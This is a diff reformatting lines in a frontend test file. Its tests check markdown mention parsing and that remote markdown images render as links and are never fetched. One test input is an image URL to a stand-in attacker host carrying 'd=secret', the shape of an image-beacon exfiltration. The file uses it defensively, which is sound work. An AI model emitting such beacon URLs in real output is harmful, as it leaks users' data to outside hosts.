@@ -104,7 +104,9 @@ test('scoped searches keep spaces, stop at newlines and use the nearest mention'
 
 test('parseMarkdownMentions reconstructs workspace reference chips and ignores external URLs', () => {
 	assert.deepEqual(
-		parseMarkdownMentions('Check [@Acme](customers/c1) and [@Sales](/app/sales) vs [@ext](https://example.com)'),
+		parseMarkdownMentions(
+			'Check [@Acme](customers/c1) and [@Sales](/app/sales) vs [@ext](https://example.com)'
+		),
 		[
 			'Check ',
 			{ kind: 'ref', label: '@Acme', text: '[@Acme](customers/c1)' },
@@ -144,13 +146,21 @@ test('overlapping events share lanes by cluster; a month is whole Monday-first w
 test('Markdown loads only same-origin images; a remote one is a link, never fetched on render', async () => {
 	// the Markdown parser loads with the first text asked for
 	const remote = await vi.waitFor(() => {
-		const html = markdown_blocks('![x](https://evil.example/p?d=secret) ![y](//evil.example/q)')?.join('');
+		const html = markdown_blocks(
+			'![x](https://evil.example/p?d=secret) ![y](//evil.example/q)'
+		)?.join('');
 		assert.ok(html !== undefined);
 		return html;
 	});
 	assert.doesNotMatch(remote, /<img/);
-	assert.match(remote, /<a href="https:\/\/evil\.example\/p\?d=secret" rel="noopener noreferrer nofollow"/);
-	assert.match(markdown_blocks('![chart](/files/chart.png)')?.join('') ?? '', /<img src="\/files\/chart\.png"/);
+	assert.match(
+		remote,
+		/<a href="https:\/\/evil\.example\/p\?d=secret" rel="noopener noreferrer nofollow"/
+	);
+	assert.match(
+		markdown_blocks('![chart](/files/chart.png)')?.join('') ?? '',
+		/<img src="\/files\/chart\.png"/
+	);
 	assert.match(
 		markdown_blocks('Ask [@Sales](/app/sales)')?.join('') ?? '',
 		/<a href="\/app\/sales" data-mention-link>@Sales<\/a>/
